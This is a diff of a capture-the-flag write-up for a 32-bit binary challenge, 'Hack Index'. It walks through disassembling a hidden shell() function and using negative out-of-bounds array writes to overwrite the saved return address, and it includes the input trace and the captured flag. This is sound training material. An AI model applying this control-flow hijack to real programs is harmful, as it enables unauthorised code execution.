@@ -1,16 +1,21 @@
 # Hack Index – (Pwn / Binary Exploitation)
 
-### Challenge Description
-> *"You can edit my array, but can you hack it?"*  
-Category: Pwn (Binary Exploitation)  
-Tool: Kali Linux  
-
-We are given a binary that allows editing an array at arbitrary indices. The task is to exploit this to gain access to hidden functionality.
+> **Note:** For the comprehensive theoretical guide, memory layout diagrams, and defense mechanics on array out-of-bounds exploits, see [05-Binary-Exploitation-Pwn/01-Array-Out-of-Bounds-and-Control-Hijack.md](../05-Binary-Exploitation-Pwn/01-Array-Out-of-Bounds-and-Control-Hijack.md).
 
 ---
 
-### Binary Analysis
-Using **GDB** to disassemble the binary revealed a hidden function:
+## Challenge Description
+> *"You can edit my array, but can you hack it?"*  
+- **Category:** Pwn (Binary Exploitation)  
+- **Environment:** Linux / Kali Linux  
+- **Author:** Vedavalli ([cybersorceresspixie@gmail.com](mailto:cybersorceresspixie@gmail.com))
+
+We are given a 32-bit ELF binary that allows editing an array at arbitrary indices. The task is to exploit out-of-bounds pointer writes to gain control of execution flow and invoke hidden functionality.
+
+---
+
+## Binary Analysis
+Disassembling the binary in **GDB** revealed a hidden function named `shell()`:
 
 ```asm
 Dump of assembler code for function shell:
@@ -27,28 +32,30 @@ Dump of assembler code for function shell:
    0x080491e4 <+34>:   leave  
    0x080491e5 <+35>:   ret
 ```
-### Key observations:
-There is a function named shell() that calls system().
-This function is not called during normal execution.
-If we can overwrite the program’s return address (or function pointer) with the address of shell(), we can execute it.
 
-### Exploitation Approach
-1. Find shell() address
-From GDB: 0x080491c2
-Convert to decimal for input:
->python3 -c "print(int('0x080491c2', 16))"
-→ 134517186
+### Key Observations:
+1. `shell()` invokes `system()` with a pointer to `/bin/sh`.
+2. This function is unreferenced in the normal execution flow of `main()`.
+3. If we overwrite the program's saved return address (`EIP`) on the stack frame with the entry address of `shell()`, the `ret` instruction will hijack control flow and spawn a shell.
 
-2. Use out-of-bounds array access
-The program allows writing to arbitrary indices (including negative).
-This lets us overwrite saved return addresses or function pointers.
+---
 
-3. Exploit steps
-Enter index -2 or -1 (out-of-bounds).
-Overwrite with 134517186 (address of shell).
-Trigger program exit to hijack execution flow.
+## Exploitation Approach
 
-### Execution
+### 1. Target Address Extraction
+- From GDB: Entrypoint of `shell()` is `0x080491c2`.
+- Convert hex address to decimal for numeric input:
+  ```bash
+  python3 -c "print(int('0x080491c2', 16))"
+  # Output: 134517186
+  ```
+
+### 2. Arbitrary Array Out-of-Bounds (OOB) Write
+- The binary accepts an arbitrary signed index (`int index`) and integer value (`int value`).
+- In C, `buffer[index]` translates directly to pointer offset arithmetic `*(buffer + index)`.
+- Passing negative indices (`-1`, `-2`) writes into higher stack memory offsets, targeting the saved `%ebp` and saved `%eip`.
+
+### 3. Execution Trace
 ```bash
 $ ./chall
 Enter the index to write at: -2
@@ -59,15 +66,21 @@ Enter the index to write at: -1
 Enter the value to write: 134517186
 Current buffer: 1 2 3 4 5 6 7 8
 
-$ run.sh
-cat flag.txt
+# Execution hijacked directly to shell()!
+$ cat flag.txt
 flag{klKib5Bm0czV}
 ```
 
-### Final Flag
->flag{klKib5Bm0czV}
+---
 
-### Lessons Learned
-Always check for hidden functions (like shell()) in binaries — they’re common in pwn challenges.
-Array out-of-bounds writes can overwrite critical control data (return addresses, function pointers).
-Knowing the address of the target function (via disassembly) allows hijacking execution flow.
+## Final Flag
+```text
+flag{klKib5Bm0czV}
+```
+
+---
+
+## Lessons Learned
+- Always check for uncalled "backdoor" functions (e.g., `shell()`, `win()`, `print_flag()`) in CTF binaries.
+- Unvalidated signed array indices allow read/write primitives across the entire stack frame.
+- Combining GDB symbol disassembly with offset calculation enables precise control-flow hijacking.
